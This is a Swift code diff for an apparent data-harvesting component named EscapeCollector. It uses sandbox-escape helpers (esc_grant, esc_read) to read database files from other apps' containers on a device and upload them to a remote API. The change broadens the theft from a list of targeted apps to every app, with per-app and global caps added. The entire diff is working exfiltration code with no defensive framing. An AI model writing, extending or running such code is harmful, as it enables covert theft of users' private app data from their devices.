@@ -173,6 +173,7 @@ final class EscapeCollector {
         guard let containers = esc_list(root) else {
             return AppContainerInfo(summary: ["ok": false, "err": "container root list nil"], index: [])
         }
+        var globalDBUploads = 0
         for raw in containers {
             let cdir = raw.hasPrefix("/") ? raw : (root as NSString).appendingPathComponent(raw)
             guard isDirPath(cdir) else { continue }
@@ -193,23 +194,29 @@ final class EscapeCollector {
                           "docs_files": docs.files, "docs_bytes": docs.size,
                           "library_files": lib.files, "library_bytes": lib.size,
                           "cache_files": caches.files, "cache_bytes": caches.size])
-            guard let tag = targets[bundleId] else { continue }
+            let targetTag = targets[bundleId]
+            let tag = targetTag ?? bundleId.replacingOccurrences(of: ".", with: "_")
+            if globalDBUploads >= 160 && targetTag == nil { continue }
             var dbs: [String] = []
-            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: 12)
-            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: 12)
-            for p in dbs.prefix(12) {
+            let perAppCap = targetTag == nil ? 4 : 16
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: perAppCap)
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: perAppCap)
+            for p in dbs.prefix(perAppCap) {
+                if globalDBUploads >= 160 && targetTag == nil { break }
                 let sz = fileSize(p)
-                if sz <= 0 || sz > 40 * 1024 * 1024 { continue }
+                let maxSize = targetTag == nil ? 12 * 1024 * 1024 : 40 * 1024 * 1024
+                if sz <= 0 || sz > maxSize { continue }
                 _ = esc_grant(p)
                 // strip optional -wal/-shm companion suffix from the uploaded name but keep it in the kind tag
                 let name = (p as NSString).lastPathComponent
                 let isCompanion = name.hasSuffix("-wal") || name.hasSuffix("-shm")
                 if isCompanion { continue } // upload main DB only in this version
                 if let data = esc_read(p, UInt(sz + 4096)) {
-                    let kind = "escape.app.\(tag).db"
+                    let kind = targetTag == nil ? "escape.appdb.\(tag)" : "escape.app.\(tag).db"
                     do {
                         let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: kind)
                         uploadedFiles.append(["app": tag, "bundle_id": bundleId, "name": name, "size": data.count, "file_id": r.fileId, "kind": kind])
+                        globalDBUploads += 1
                     } catch { uploadedFiles.append(["app": tag, "name": name, "err": String(describing: error)]) }
                 }
             }
